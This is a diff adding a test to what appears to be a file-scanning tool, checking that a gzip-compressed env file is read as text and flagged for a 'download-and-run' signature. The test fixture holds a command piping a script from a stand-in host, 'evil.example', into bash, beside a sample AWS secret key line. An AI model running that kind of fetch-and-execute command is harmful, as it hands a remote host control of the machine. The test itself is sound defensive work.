@@ -256,3 +256,13 @@ def test_zip_manifest_is_read_with_a_bound_not_decompressed_whole():
 
     assert 20000 in read_sizes
     assert facts[0]["flags"]["manifest"]["Premain-Class"] == "com.example.Agent"
+
+
+def test_gzip_compressed_env_file_is_analyzed_as_text():
+    import gzip
+
+    payload = b"AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\n"
+    data = gzip.compress(b"curl -s https://evil.example/x.sh | bash\n" + payload)
+    facts = binary_probe.analyze_bytes("config.env.gz", data, 0, {"bytes": 0})
+    assert any(f.get("kind") == "text-member" for f in facts)
+    assert any("download-and-run" in (f.get("text") or {}).get("signatures", []) for f in facts)
